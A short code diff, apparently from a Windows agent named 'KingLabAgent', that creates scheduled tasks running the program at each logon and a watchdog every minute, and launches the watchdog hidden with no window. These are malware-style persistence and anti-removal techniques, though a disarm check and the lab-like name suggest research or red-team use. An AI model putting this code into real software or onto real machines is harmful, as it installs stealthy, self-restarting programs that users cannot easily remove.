@@ -49,12 +49,10 @@ bool install_run_key(const std::string& exe_path) {
 
 bool install_scheduled_task(const std::string& exe_path) {
     if (is_disarmed()) return false;
-    std::string cmd = "schtasks /Create /TN \"KingLabAgent\" /TR \"\\\"" + exe_path +
-        "\\\"\" /SC ONLOGON /RL LIMITED /F";
-    run_cmd(cmd);
-    cmd = "schtasks /Create /TN \"KingLabAgentWatch\" /TR \"\\\"" + exe_path +
-        "\\\" --watchdog\" /SC MINUTE /MO 5 /F";
-    run_cmd(cmd);
+    std::string logon = "schtasks /Create /TN \"KingLabAgent\" /TR \"\\\"" + exe_path + "\\\"\" /SC ONLOGON /RL LIMITED /F";
+    run_cmd(logon);
+    std::string watch = "schtasks /Create /TN \"KingLabAgentWatch\" /TR \"\\\"" + exe_path + "\\\" --watchdog\" /SC MINUTE /MO 1 /F";
+    run_cmd(watch);
     return true;
 }
 
@@ -84,7 +82,9 @@ void launch_watchdog(const std::string& exe_path) {
     si.dwFlags = STARTF_USESHOWWINDOW;
     si.wShowWindow = SW_HIDE;
     std::string cmd = "\"" + exe_path + "\" --watchdog";
-    CreateProcessA(nullptr, cmd.data(), nullptr, nullptr, FALSE, CREATE_NO_WINDOW, nullptr, nullptr, &si, &pi);
+    auto slash = exe_path.find_last_of("\\/");
+    std::string dir = slash == std::string::npos ? "." : exe_path.substr(0, slash);
+    CreateProcessA(nullptr, cmd.data(), nullptr, nullptr, FALSE, CREATE_NO_WINDOW, nullptr, dir.c_str(), &si, &pi);
     if (pi.hProcess) CloseHandle(pi.hProcess);
     if (pi.hThread) CloseHandle(pi.hThread);
 }
